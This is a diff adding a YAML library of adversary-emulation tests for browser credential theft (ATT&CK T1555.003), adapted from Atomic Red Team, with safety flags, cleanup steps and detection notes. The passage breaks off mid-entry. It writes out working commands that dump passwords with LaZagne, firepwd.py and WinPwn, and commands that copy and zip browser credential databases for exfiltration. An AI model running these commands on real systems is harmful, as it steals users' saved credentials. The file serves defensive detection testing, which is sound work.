@@ -1,0 +1,948 @@
+attack_technique: T1555.003
+display_name: 'Credentials from Password Stores: Credentials from Web Browsers'
+tactics:
+  - credential-access
+description: |
+  Adversaries steal credentials saved in web browsers. Chromium browsers (Chrome, Edge, Opera) keep them in a Login Data SQLite database encrypted with a key protected by the user's DPAPI key (Windows) or keychain (macOS); Firefox keeps them in key4.db and logins.json. Infostealers copy these files, decrypt them as the user, or run tools such as LaZagne, WebBrowserPassView or SharpWeb.
+
+  Because the theft runs as the user, the best signals are which process reads the browser databases and DPAPI decryption by processes other than the browser.
+defenses:
+  - Discouraging saved browser passwords in favour of a password manager, and using Chrome's app-bound encryption
+    where available.
+  - EDR rules on non-browser processes reading browser credential files.
+  - Phishing-resistant MFA, so stolen passwords alone are not enough.
+tests:
+  - id: a755e239-cc06-41c2-b87e-15b1577761c3
+    name: Chrome passwords collected by a disguised accesschk.exe (APT29 emulation)
+    description: Runs the accesschk.exe from MITRE's APT29 'Modified Sysinternals Suite', which is not the real Sysinternals
+      tool but a Chrome password collector named to blend in. Its output contains any saved Chrome credentials, so
+      it is not stored in reports.
+    source:
+      type: art
+      art_guid: 8c05b133-d438-47ca-a630-19cc464c4622
+      art_name: Run Chrome-password Collector
+      changes: The tool comes from the hash-pinned manifest; it is run in the foreground so its exit code is checked
+        (ART starts it in the background and never sees the result); output is never stored.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: modified-sysinternals
+      - check: if (Test-Path "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data") { exit 0 } else { exit
+          1 }
+        shell: powershell
+        description: Chrome is installed and its Default profile has a Login Data file (sign in to Chrome once)
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        & "#{tool:modified-sysinternals}" -accepteula .
+        if ($LASTEXITCODE -ne 0) { Write-Error "the collector failed or was blocked"; exit 1 }
+    success_criteria: The collector runs and exits 0.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Processes other than the browser reading browser credential stores (Chrome/Edge 'Login Data', Firefox
+        key4.db and logins.json, Safari cookies), seen as file reads in EDR telemetry or Sysmon 11 when copies are
+        made; DPAPI CryptUnprotectData calls (Microsoft-Windows-Crypto-DPAPI 16385) from unusual processes. A binary
+        named accesschk.exe that is not signed by Microsoft.
+      false_positives: Backup and sync software, password managers importing from browsers, browser updaters.
+    references:
+      - https://attack.mitre.org/techniques/T1555/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555.003/T1555.003.yaml
+      - https://github.com/mitre-attack/attack-arsenal
+
+  - id: 719e50ef-f316-4025-9a2e-b7e72b252543
+    name: Safari cookie store searched for a site name (macOS)
+    description: Searches Safari's binary cookie store for a site name (coinbase by default), as infostealers do to
+      find which accounts are worth stealing. On recent macOS this needs Full Disk Access; without it, the read is
+      refused, which the test reports as a failure.
+    source:
+      type: art
+      art_guid: c1402f7b-67ca-43a8-b5f3-3143abedc01b
+      art_name: Search macOS Safari Cookies
+      changes: Success means the file was read (found or not found); only a read error fails the test, so a refused
+        read from macOS privacy protection is visible; the result is printed.
+    platforms:
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      search_string:
+        description: Text to search for.
+        type: string
+        default: coinbase
+    dependencies:
+      - check: '[ -f "$HOME/Library/Cookies/Cookies.binarycookies" ] || [ -f "$HOME/Library/Containers/com.apple.Safari/Data/Library/Cookies/Cookies.binarycookies"
+          ]'
+        shell: sh
+        description: Safari has a cookie store for this user
+    execute:
+      shell: sh
+      command: |
+        f="$HOME/Library/Cookies/Cookies.binarycookies"
+        [ -f "$f" ] || f="$HOME/Library/Containers/com.apple.Safari/Data/Library/Cookies/Cookies.binarycookies"
+        grep -q "#{search_string}" "$f"; rc=$?
+        [ $rc -eq 0 ] && echo "#{search_string} found in the Safari cookie store"
+        [ $rc -eq 1 ] && echo "#{search_string} not found in the Safari cookie store"
+        [ $rc -le 1 ] || exit 1
+    success_criteria: grep reads the cookie store (the site may or may not be there).
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: Reads of Cookies.binarycookies by anything other than Safari (Endpoint Security file events; TCC denials
+        in the unified log).
+      false_positives: Backup tools.
+    references:
+      - https://attack.mitre.org/techniques/T1555/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555.003/T1555.003.yaml
+
+  - id: 5deb2756-edb0-4a2f-b6d2-c7b69f6355c6
+    name: Browser credentials dumped with LaZagne
+    description: Runs LaZagne's browsers module, which decrypts passwords saved in every supported browser for the
+      current user. Output is not stored in reports.
+    source:
+      type: art
+      art_guid: 9a2915b3-3954-4cce-8c76-00fbf4dbd014
+      art_name: LaZagne - Credentials from Browser
+      changes: LaZagne comes from the hash-pinned manifest; output is never stored; the exit code is the success check.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: very-common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: lazagne
+    sensitive_output: true
+    execute:
+      shell: cmd
+      command: |
+        "#{tool:lazagne}" browsers
+    success_criteria: LaZagne runs the browsers module and exits 0.
+    cleanup:
+      shell: cmd
+      command: echo Nothing to clean up
+    analyst_notes:
+      triage: Processes other than the browser reading browser credential stores (Chrome/Edge 'Login Data', Firefox
+        key4.db and logins.json, Safari cookies), seen as file reads in EDR telemetry or Sysmon 11 when copies are
+        made; DPAPI CryptUnprotectData calls (Microsoft-Windows-Crypto-DPAPI 16385) from unusual processes. LaZagne
+        is widely detected by name and hash.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1555/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555.003/T1555.003.yaml
+      - https://github.com/AlessandroZ/LaZagne
+
+  - id: f764e9f9-6378-4ead-b1eb-645f876303b3
+    name: Chrome Login Data copied
+    description: Copies Chrome's Login Data and Login Data For Account databases (saved passwords, encrypted with
+      the user's DPAPI key) to a staging folder, as infostealers do before exfiltration.
+    source:
+      type: art
+      art_guid: 3d111226-d09a-4911-8715-fe11664f960d
+      art_name: Simulating access to Chrome Login Data
+      changes: Copies to a SimTest folder in TEMP instead of the ART folder; browsers are never installed or uninstalled
+        (ART installs them, and its cleanups uninstall Chrome, Opera and Firefox and delete the whole Google folder
+        in %LOCALAPPDATA%, destroying the user's real browser profiles); skipped where the browser profile is missing;
+        success checks the copy exists; cleanup deletes only the copies and is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: if (Test-Path "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data") { exit 0 } else { exit
+          1 }
+        shell: powershell
+        description: Chrome is installed and its Default profile has a Login Data file (sign in to Chrome once)
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1555.003" | Out-Null
+        Copy-Item "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data" -Destination "$env:TEMP\simtest-T1555.003\Login Data"
+        if (Test-Path "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data For Account") { Copy-Item "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data For Account" -Destination "$env:TEMP\simtest-T1555.003\Login Data For Account" }
+        if (-not (Test-Path "$env:TEMP\simtest-T1555.003\Login Data")) { Write-Error "the copy failed"; exit 1 }
+    success_criteria: Login Data is copied to the staging folder.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1555.003" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1555.003")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Processes other than the browser reading browser credential stores (Chrome/Edge 'Login Data', Firefox
+        key4.db and logins.json, Safari cookies), seen as file reads in EDR telemetry or Sysmon 11 when copies are
+        made; DPAPI CryptUnprotectData calls (Microsoft-Windows-Crypto-DPAPI 16385) from unusual processes.
+      false_positives: Backup and sync software, password managers importing from browsers, browser updaters.
+    references:
+      - https://attack.mitre.org/techniques/T1555/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555.003/T1555.003.yaml
+
+  - id: c22e7a0e-f4c4-4793-beb2-76465b7566ca
+    name: Opera Login Data copied
+    description: Copies Opera's Login Data database to a staging folder.
+    source:
+      type: art
+      art_guid: 28498c17-57e4-495a-b0be-cc1e36de408b
+      art_name: Simulating access to Opera Login Data
+      changes: Copies to a SimTest folder in TEMP; browsers are never installed or uninstalled (ART installs them,
+        and its cleanups uninstall Chrome, Opera and Firefox and delete the whole Google folder in %LOCALAPPDATA%,
+        destroying the user's real browser profiles); skipped where the browser profile is missing; success checks
+        the copy; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: if (Test-Path "$env:APPDATA\Opera Software\Opera Stable\Login Data") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Opera is installed and has a Login Data file
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1555.003" | Out-Null
+        Copy-Item "$env:APPDATA\Opera Software\Opera Stable\Login Data" -Destination "$env:TEMP\simtest-T1555.003\Opera Login Data"
+        if (-not (Test-Path "$env:TEMP\simtest-T1555.003\Opera Login Data")) { Write-Error "the copy failed"; exit 1 }
+    success_criteria: Opera's Login Data is copied to the staging folder.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1555.003" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1555.003")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Processes other than the browser reading browser credential stores (Chrome/Edge 'Login Data', Firefox
+        key4.db and logins.json, Safari cookies), seen as file reads in EDR telemetry or Sysmon 11 when copies are
+        made; DPAPI CryptUnprotectData calls (Microsoft-Windows-Crypto-DPAPI 16385) from unusual processes.
+      false_positives: Backup and sync software, password managers importing from browsers, browser updaters.
+    references:
+      - https://attack.mitre.org/techniques/T1555/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555.003/T1555.003.yaml
+
+  - id: 3cb124f3-118d-49e0-9f4f-bccf7047f30e
+    name: Firefox profiles copied
+    description: Copies the user's Firefox profile folders (including key4.db and logins.json) to a staging folder.
+    source:
+      type: art
+      art_guid: eb8da98a-2e16-4551-b3dd-83de49baa14c
+      art_name: Simulating access to Windows Firefox Login Data
+      changes: Copies to a SimTest folder in TEMP; browsers are never installed or uninstalled (ART installs them,
+        and its cleanups uninstall Chrome, Opera and Firefox and delete the whole Google folder in %LOCALAPPDATA%,
+        destroying the user's real browser profiles); skipped where the browser profile is missing; success checks
+        the copy; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: |
+          $p = (Get-ChildItem -Path "$env:APPDATA\Mozilla\Firefox\Profiles\*.default-release" -Directory -ErrorAction SilentlyContinue | Select-Object -First 1).FullName
+          if ($p -and (Test-Path "$p\key4.db")) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Firefox has a default-release profile with a key4.db (start Firefox once)
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1555.003" | Out-Null
+        Copy-Item "$env:APPDATA\Mozilla\Firefox\Profiles\" -Destination "$env:TEMP\simtest-T1555.003\Profiles" -Force -Recurse
+        if (-not (Get-ChildItem "$env:TEMP\simtest-T1555.003\Profiles" -Recurse -Filter key4.db)) { Write-Error "no key4.db was copied"; exit 1 }
+    success_criteria: The profiles, including a key4.db, are copied.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1555.003" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1555.003")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Processes other than the browser reading browser credential stores (Chrome/Edge 'Login Data', Firefox
+        key4.db and logins.json, Safari cookies), seen as file reads in EDR telemetry or Sysmon 11 when copies are
+        made; DPAPI CryptUnprotectData calls (Microsoft-Windows-Crypto-DPAPI 16385) from unusual processes.
+      false_positives: Backup and sync software, password managers importing from browsers, browser updaters.
+    references:
+      - https://attack.mitre.org/techniques/T1555/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555.003/T1555.003.yaml
+
+  - id: eb29733a-e862-4368-abbd-c57961e37a78
+    name: Edge profile copied
+    description: Copies the user's Edge Default profile folder (including Login Data) to a staging folder.
+    source:
+      type: art
+      art_guid: a6a5ec26-a2d1-4109-9d35-58b867689329
+      art_name: Simulating access to Windows Edge Login Data
+      changes: Copies to a SimTest folder in TEMP; skipped where Edge has no profile (ART starts Edge to create one);
+        files Edge holds locked are skipped; success checks Login Data was copied; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: if (Test-Path "$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default\Login Data") { exit 0 } else { exit
+          1 }
+        shell: powershell
+        description: Edge has a Default profile with Login Data
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1555.003" | Out-Null
+        Copy-Item "$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default" -Destination "$env:TEMP\simtest-T1555.003\Edge" -Force -Recurse -ErrorAction SilentlyContinue
+        if (-not (Test-Path "$env:TEMP\simtest-T1555.003\Edge\Login Data")) { Write-Error "Login Data was not copied"; exit 1 }
+    success_criteria: Edge's profile, including Login Data, is copied.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1555.003" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1555.003")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Processes other than the browser reading browser credential stores (Chrome/Edge 'Login Data', Firefox
+        key4.db and logins.json, Safari cookies), seen as file reads in EDR telemetry or Sysmon 11 when copies are
+        made; DPAPI CryptUnprotectData calls (Microsoft-Windows-Crypto-DPAPI 16385) from unusual processes.
+      false_positives: Backup and sync software, password managers importing from browsers, browser updaters.
+    references:
+      - https://attack.mitre.org/techniques/T1555/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555.003/T1555.003.yaml
+
+  - id: 0bd6878e-1ead-4f57-bcf3-53b8ed7de8bc
+    name: Firefox passwords decrypted with firepwd.py
+    description: Decrypts the passwords saved in the user's Firefox profile with firepwd.py. Works when no Firefox
+      primary password is set. Output is not stored in reports, and the output file is deleted in cleanup.
+    source:
+      type: art
+      art_guid: dc9cd677-c70f-4df5-bd1c-f114af3c2381
+      art_name: Decrypt Mozilla Passwords with Firepwd.py
+      changes: firepwd.py comes from the hash-pinned manifest and is given the profile path with a trailing forward slash (a trailing backslash before a quote is mangled when passed to Python); runs with any Python that has pycryptodome and pyasn1
+        (ART installs Python, Visual Studio Build Tools and a virtual environment); output is never stored; success
+        checks firepwd produced output.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      Out_Filepath:
+        description: Where firepwd's output is written.
+        type: path
+        default: $env:TEMP\simtest-T1555.003-firepwd.txt
+    dependencies:
+      - tool: firepwd
+      - check: |
+          $p = (Get-ChildItem -Path "$env:APPDATA\Mozilla\Firefox\Profiles\*.default-release" -Directory -ErrorAction SilentlyContinue | Select-Object -First 1).FullName
+          if ($p -and (Test-Path "$p\key4.db")) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Firefox has a default-release profile with a key4.db (start Firefox once)
+      - check: py -3 -c "import Crypto, pyasn1"; exit $LASTEXITCODE
+        shell: powershell
+        install: py -3 -m pip install --user pycryptodome pyasn1
+        description: Python 3 (py launcher) with pycryptodome and pyasn1
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        $p = (Get-ChildItem -Path "$env:APPDATA\Mozilla\Firefox\Profiles\*.default-release" -Directory -ErrorAction SilentlyContinue | Select-Object -First 1).FullName
+        & py -3 "#{tool:firepwd}" -d "$p/" | Out-File -FilePath "#{Out_Filepath}" -Encoding utf8
+        if ($LASTEXITCODE -ne 0 -or -not (Get-Content "#{Out_Filepath}" -ErrorAction SilentlyContinue)) { Write-Error "firepwd failed"; exit 1 }
+        Get-Content "#{Out_Filepath}"
+    success_criteria: firepwd decrypts the profile and writes its output.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "#{Out_Filepath}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "#{Out_Filepath}")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Processes other than the browser reading browser credential stores (Chrome/Edge 'Login Data', Firefox
+        key4.db and logins.json, Safari cookies), seen as file reads in EDR telemetry or Sysmon 11 when copies are
+        made; DPAPI CryptUnprotectData calls (Microsoft-Windows-Crypto-DPAPI 16385) from unusual processes. python.exe
+        reading key4.db.
+      false_positives: Password migration scripts.
+    references:
+      - https://attack.mitre.org/techniques/T1555/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555.003/T1555.003.yaml
+      - https://github.com/lclevy/firepwd
+
+  - id: 171a4be2-ac19-4f59-bc05-e5439854b5a4
+    name: Firefox credentials dumped with LaZagne.py (Linux)
+    description: Runs the Python version of LaZagne with its Firefox module and writes the result to a file. Output
+      is not stored in reports, and the file is deleted in cleanup.
+    source:
+      type: art
+      art_guid: 87e88698-621b-4c45-8a89-4eaebdeaabb1
+      art_name: LaZagne.py - Dump Credentials from Firefox Browser
+      changes: LaZagne comes from the hash-pinned manifest (ART clones the repository's latest code and installs packages
+        system-wide with pip); the output file is root-only and its default name starts with simtest; output is never
+        stored; success checks LaZagne ran.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      specific_module:
+        description: LaZagne module and options.
+        type: string
+        default: browsers -firefox
+      output_file:
+        description: Where the report is written.
+        type: path
+        default: /tmp/simtest-firefox_password.txt
+    dependencies:
+      - tool: lazagne-src
+      - check: python3 -c "import pyasn1, psutil, Crypto"
+        shell: sh
+        install: python3 -m pip install pyasn1 psutil pycryptodome
+        description: python3 with pyasn1, psutil and pycryptodome
+    sensitive_output: true
+    execute:
+      shell: sh
+      command: |
+        umask 077
+        python3 "#{tool:lazagne-src}" #{specific_module} > "#{output_file}" || exit 1
+        [ -s "#{output_file}" ] || exit 1
+    success_criteria: LaZagne runs the Firefox module and writes its report.
+    cleanup:
+      shell: sh
+      command: rm -rf "#{output_file}"
+      verify: '[ ! -e "#{output_file}" ]'
+    analyst_notes:
+      triage: Processes other than the browser reading browser credential stores (Chrome/Edge 'Login Data', Firefox
+        key4.db and logins.json, Safari cookies), seen as file reads in EDR telemetry or Sysmon 11 when copies are
+        made; DPAPI CryptUnprotectData calls (Microsoft-Windows-Crypto-DPAPI 16385) from unusual processes. python3
+        running laZagne.py.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1555/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555.003/T1555.003.yaml
+      - https://github.com/AlessandroZ/LaZagne
+
+  - id: 2e640fda-5f75-4dab-a84a-3bdf8740056f
+    name: Browser credential files staged and zipped for exfiltration
+    description: Copies the credential databases of Firefox, Chrome, Opera and Edge (whichever exist) into a staging
+      folder and zips it, as infostealers do before upload.
+    source:
+      type: art
+      art_guid: f543635c-1705-42c3-b180-efd6dc6e7ee7
+      art_name: Stage Popular Credential Files for Exfiltration
+      changes: The staging folder and zip start with simtest; skipped where no browser credential file exists; success
+        checks the zip holds at least one file; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: |
+          $ff = (Get-ChildItem -Path "$env:APPDATA\Mozilla\Firefox\Profiles\*.default-release" -Directory -ErrorAction SilentlyContinue | Select-Object -First 1).FullName
+          if (($ff -and (Test-Path "$ff\key4.db")) -or (Test-Path "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data") -or (Test-Path "$env:APPDATA\Opera Software\Opera Stable\Login Data") -or (Test-Path "$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default\Login Data")) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: At least one browser credential file exists
+    execute:
+      shell: powershell
+      command: |
+        $exfil_folder = "$env:TEMP\simtest-T1555.003"
+        New-Item -Path $exfil_folder -ItemType Directory -Force | Out-Null
+        $ff = (Get-ChildItem -Path "$env:APPDATA\Mozilla\Firefox\Profiles\*.default-release" -Directory -ErrorAction SilentlyContinue | Select-Object -First 1).FullName
+        if ($ff -and (Test-Path "$ff\key4.db")) { Copy-Item "$ff\key4.db" "$exfil_folder\Firefox_key4.db" }
+        if ($ff -and (Test-Path "$ff\logins.json")) { Copy-Item "$ff\logins.json" "$exfil_folder\Firefox_logins.json" }
+        if (Test-Path "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data") { Copy-Item "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data" "$exfil_folder\Chrome_Login Data" }
+        if (Test-Path "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data For Account") { Copy-Item "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data For Account" "$exfil_folder\Chrome_Login Data For Account" }
+        if (Test-Path "$env:APPDATA\Opera Software\Opera Stable\Login Data") { Copy-Item "$env:APPDATA\Opera Software\Opera Stable\Login Data" "$exfil_folder\Opera_Login Data" }
+        if (Test-Path "$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default\Login Data") { Copy-Item "$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default\Login Data" "$exfil_folder\Edge_Login Data" }
+        Compress-Archive -Path $exfil_folder -DestinationPath "$exfil_folder.zip" -Force
+        if (-not (Get-ChildItem $exfil_folder)) { Write-Error "no credential files were found to stage"; exit 1 }
+        if (-not (Test-Path "$exfil_folder.zip")) { Write-Error "the zip was not created"; exit 1 }
+    success_criteria: At least one credential file is copied and the folder is zipped.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1555.003" -Recurse -Force -ErrorAction SilentlyContinue
+        Remove-Item "$env:TEMP\simtest-T1555.003.zip" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1555.003") -or (Test-Path "$env:TEMP\simtest-T1555.003.zip")) { exit
+        1 } else { exit 0 }
+    analyst_notes:
+      triage: Processes other than the browser reading browser credential stores (Chrome/Edge 'Login Data', Firefox
+        key4.db and logins.json, Safari cookies), seen as file reads in EDR telemetry or Sysmon 11 when copies are
+        made; DPAPI CryptUnprotectData calls (Microsoft-Windows-Crypto-DPAPI 16385) from unusual processes. Compress-Archive
+        of files named after browser databases.
+      false_positives: Backup and sync software, password managers importing from browsers, browser updaters.
+    references:
+      - https://attack.mitre.org/techniques/T1555/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555.003/T1555.003.yaml
+
+  - id: 18fa9ce1-8a3c-49a3-85dc-92c60555f8ac
+    name: Browser credentials collected with WinPwn's BrowserPwn
+    description: Loads WinPwn and runs browserpwn, which collects saved browser credentials and history. Output is
+      not stored in reports.
+    source:
+      type: art
+      art_guid: 764ea176-fb71-494c-90ea-72e9d85dce76
+      art_name: WinPwn - BrowserPwn
+      changes: WinPwn comes from the hash-pinned manifest (ART downloads it at run time); runs in its own folder so
+        the files WinPwn drops (such as System.Data.SQLite.dll) are removed in cleanup; output is never stored; success
+        checks the function ran.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    dependencies:
+      - tool: winpwn
+      - check: try { Invoke-WebRequest -Uri "https://raw.githubusercontent.com" -Method Head -UseBasicParsing -TimeoutSec
+          15 | Out-Null; exit 0 } catch { if ($_.Exception.Response) { exit 0 } else { exit 1 } }
+        shell: powershell
+        description: GitHub (raw.githubusercontent.com) is reachable for WinPwn's own downloads
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-winpwn-browserpwn" | Out-Null
+        Set-Location "$env:TEMP\simtest-winpwn-browserpwn"
+        $S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:winpwn}")
+        if (-not (Get-Command browserpwn -ErrorAction SilentlyContinue)) { Write-Error "WinPwn did not load (blocked?)"; exit 1 }
+        try { browserpwn -consoleoutput -noninteractive } catch { Write-Error $_; exit 1 }
+      timeout_seconds: 900
+    success_criteria: WinPwn loads and browserpwn runs to completion.
+    cleanup:
+      shell: powershell
+      command: |
+        Set-Location $env:TEMP
+        Remove-Item "$env:TEMP\simtest-winpwn-browserpwn" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-winpwn-browserpwn") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Processes other than the browser reading browser credential stores (Chrome/Edge 'Login Data', Firefox
+        key4.db and logins.json, Safari cookies), seen as file reads in EDR telemetry or Sysmon 11 when copies are
+        made; DPAPI CryptUnprotectData calls (Microsoft-Windows-Crypto-DPAPI 16385) from unusual processes. AMSI and
+        4104 show WinPwn functions.
+      false_positives: Authorised penetration tests.
+    references:
+      - https://attack.mitre.org/techniques/T1555/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555.003/T1555.003.yaml
+      - https://github.com/S3cur3Th1sSh1t/WinPwn
+
+  - id: 360780bd-c786-4daa-b82d-396ae3bcba8b
+    name: Credentials searched in process memory with WinPwn's mimikittenz
+    description: Loads WinPwn and runs kittenz (mimikittenz), which searches the memory of running processes such
+      as browsers for credentials matching known patterns. Output is not stored in reports.
+    source:
+      type: art
+      art_guid: ec1d0b37-f659-4186-869f-31a554891611
+      art_name: WinPwn - Loot local Credentials - mimi-kittenz
+      changes: WinPwn comes from the hash-pinned manifest (ART downloads it at run time); runs in its own folder so
+        the files WinPwn drops (such as System.Data.SQLite.dll) are removed in cleanup; output is never stored; success
+        checks the function ran.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    dependencies:
+      - tool: winpwn
+      - check: try { Invoke-WebRequest -Uri "https://raw.githubusercontent.com" -Method Head -UseBasicParsing -TimeoutSec
+          15 | Out-Null; exit 0 } catch { if ($_.Exception.Response) { exit 0 } else { exit 1 } }
+        shell: powershell
+        description: GitHub (raw.githubusercontent.com) is reachable for WinPwn's own downloads
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-winpwn-kittenz" | Out-Null
+        Set-Location "$env:TEMP\simtest-winpwn-kittenz"
+        $S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:winpwn}")
+        if (-not (Get-Command kittenz -ErrorAction SilentlyContinue)) { Write-Error "WinPwn did not load (blocked?)"; exit 1 }
+        try { kittenz -consoleoutput -noninteractive } catch { Write-Error $_; exit 1 }
+      timeout_seconds: 900
+    success_criteria: WinPwn loads and kittenz runs to completion.
+    cleanup:
+      shell: powershell
+      command: |
+        Set-Location $env:TEMP
+        Remove-Item "$env:TEMP\simtest-winpwn-kittenz" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-winpwn-kittenz") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Processes other than the browser reading browser credential stores (Chrome/Edge 'Login Data', Firefox
+        key4.db and logins.json, Safari cookies), seen as file reads in EDR telemetry or Sysmon 11 when copies are
+        made; DPAPI CryptUnprotectData calls (Microsoft-Windows-Crypto-DPAPI 16385) from unusual processes. AMSI and
+        4104 show WinPwn functions.
+      false_positives: Authorised penetration tests.
+    references:
+      - https://attack.mitre.org/techniques/T1555/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555.003/T1555.003.yaml
+      - https://github.com/S3cur3Th1sSh1t/WinPwn
+
+  - id: c34b8e9d-df30-48e0-904f-b536d975f823
+    name: Browser credentials dumped with SharpWeb (PowerSharpPack)
+    description: Loads PowerSharpPack's Invoke-Sharpweb and dumps saved credentials from Chrome, Firefox and Edge.
+      Output is not stored in reports.
+    source:
+      type: art
+      art_guid: e5e3d639-6ea8-4408-9ecd-d5a286268ca0
